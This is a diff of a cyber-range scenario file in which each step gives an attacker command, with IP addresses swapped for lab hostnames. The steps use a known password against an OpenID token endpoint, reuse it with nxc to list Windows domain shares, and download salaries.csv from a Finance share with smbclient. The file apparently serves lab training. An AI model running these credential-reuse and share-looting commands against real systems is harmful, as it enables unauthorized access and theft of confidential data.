@@ -3,7 +3,7 @@
     {
       "title": "The attacker does not know the password yet",
       "on_node": "operator",
-      "command": "curl -s -m 30 http://10.83.30.20:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' | tee /tmp/before.txt",
+      "command": "curl -s -m 30 http://idp:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' | tee /tmp/before.txt",
       "verify": {
         "kind": "exec",
         "on_node": "operator",
@@ -31,7 +31,7 @@
     {
       "title": "The attacker logs in to the staff portal as mia.hart",
       "on_node": "operator",
-      "command": "curl -s -m 30 http://10.83.30.20:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' > /tmp/token.txt",
+      "command": "curl -s -m 30 http://idp:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' > /tmp/token.txt",
       "verify": {
         "kind": "exec",
         "on_node": "operator",
@@ -49,7 +49,7 @@
     {
       "title": "The same password opens the Windows domain",
       "on_node": "operator",
-      "command": "nxc smb 10.83.30.21 -d labforge.local -u mia.hart -p 'Reset-2026-Now' --shares | tee /tmp/shares.txt",
+      "command": "nxc smb lab-dc -d labforge.local -u mia.hart -p 'Reset-2026-Now' --shares | tee /tmp/shares.txt",
       "verify": {
         "kind": "exec",
         "on_node": "operator",
@@ -59,7 +59,7 @@
     {
       "title": "The attacker reads the salaries",
       "on_node": "operator",
-      "command": "rm -f /tmp/salaries.csv; smbclient //10.83.30.21/Finance -U 'LABFORGE/mia.hart%Reset-2026-Now' -c 'get salaries.csv /tmp/salaries.csv'",
+      "command": "rm -f /tmp/salaries.csv; smbclient //lab-dc/Finance -U 'LABFORGE/mia.hart%Reset-2026-Now' -c 'get salaries.csv /tmp/salaries.csv'",
       "verify": {
         "kind": "exec",
         "on_node": "operator",
